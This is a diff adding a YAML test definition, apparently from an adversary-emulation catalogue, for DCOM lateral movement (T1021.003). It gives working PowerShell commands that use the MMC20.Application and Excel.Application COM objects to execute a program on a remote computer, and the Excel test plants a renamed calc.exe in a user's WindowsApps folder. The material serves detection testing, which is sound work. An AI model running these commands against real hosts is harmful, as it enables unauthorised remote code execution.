@@ -1,0 +1,55 @@
+technique_id: T1021.003
+name: 'Remote Services: Distributed Component Object Model'
+platform: windows
+tests:
+- name: PowerShell Lateral Movement using MMC20
+  description: 'Powershell lateral movement using the mmc20 application com object.
+
+
+    Reference:
+
+
+    https://blog.cobaltstrike.com/2017/01/24/scripting-matt-nelsons-mmc20-application-lateral-movement-technique/
+
+
+    Upon successful execution, cmd will spawn calc.exe on a remote computer.'
+  command: '[activator]::CreateInstance([type]::GetTypeFromProgID("MMC20.application","#{computer_name}")).Document.ActiveView.ExecuteShellCommand("c:\windows\system32\calc.exe",
+    $null, $null, "7")
+
+    '
+  cleanup: ''
+  input_arguments:
+    computer_name:
+      description: Name of Computer
+      type: string
+      default: localhost
+- name: PowerShell Lateral Movement Using Excel Application Object
+  description: 'Powershell lateral movement using the Excel COM objects.
+
+
+    Reference:
+
+
+    https://posts.specterops.io/lateral-movement-abuse-the-power-of-dcom-excel-application-3c016d0d9922
+
+
+    Upon successful execution, cmd will spawn calc.exe on a remote computer.'
+  command: 'copy c:\windows\system32\calc.exe ''C:\users\#{user}\AppData\local\Microsoft\WindowsApps\foxprow.exe''
+
+    $com = [System.Activator]::CreateInstance([type]::GetTypeFromProgID("Excel.Application","#{computer_name}"))
+
+    $com.ActivateMicrosoftApp("5")
+
+    '
+  cleanup: 'Remove-Item ''C:\users\#{user}\AppData\local\Microsoft\WindowsApps\foxprow.exe''
+
+    '
+  input_arguments:
+    computer_name:
+      description: Hostname or IP
+      type: string
+      default: localhost
+    user:
+      description: Name of user
+      type: string
+      default: admin
